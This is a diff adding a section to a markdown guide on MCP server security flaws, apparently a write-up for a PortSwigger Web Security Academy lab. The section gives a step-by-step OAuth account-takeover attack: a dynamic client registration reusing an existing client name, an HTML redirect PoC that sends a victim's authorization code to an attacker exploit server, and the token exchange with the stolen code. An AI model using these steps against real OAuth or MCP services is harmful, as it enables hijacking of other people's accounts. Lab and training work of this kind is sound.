@@ -88,3 +88,29 @@ To test for this, send three requests: one with no token, one with a valid token
 ### 5. MCP session ID used for authentication
 Versions of the specification that use Mcp-Session-Id state that servers must not use sessions for authentication. Despite this, some servers check the user's token only during initialize, and then trust the Mcp-Session-Id header alone for every later request.
 If the server generates session IDs that are predictable, such as sequential numbers, you may be able to guess another user's session ID. You can then act as that user without knowing their token. In our case it was predictable.
+### 6. MCP OAuth account takeover via dynamic client registration
+The steps are:
+* Registering a client with the name that was already existed so that consent screen can skipped when share PoC to victim.
+```json
+{
+  "client_name": "Shop Assistant",
+  "redirect_uris": [
+    "https://YOUR-EXPLOIT-SERVER-ID.exploit-server.net/callback"
+  ]
+}
+```
+* Prepare the PoC as below to get the code on your attacker server:
+```html
+  <script>
+location = 'https://YOUR-LAB-ID.web-security-academy.net/oauth/authorize?response_type=code&client_id=YOUR-CLIENT-ID&redirect_uri=https://YOUR-EXPLOIT-SERVER-ID.exploit-server.net/callback&state=1&code_challenge=E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM&code_challenge_method=S256';
+</script>
+```
+* Request the access token by passing code and verifier value.
+```
+POST /oauth/token HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+
+grant_type=authorization_code&code=STOLEN-CODE&client_id=YOUR-CLIENT-ID&redirect_uri=https://YOUR-EXPLOIT-SERVER-ID.exploit-server.net/callback&code_verifier=dBjftJeZ4CVP-mB92K27uhbUJU1p1r_wW1gFWFOEjXk
+```
+* Use the access token obtained on the MCP tools.
+https://portswigger.net/web-security/mcp/lab-mcp-oauth-account-takeover-via-dynamic-client-registration
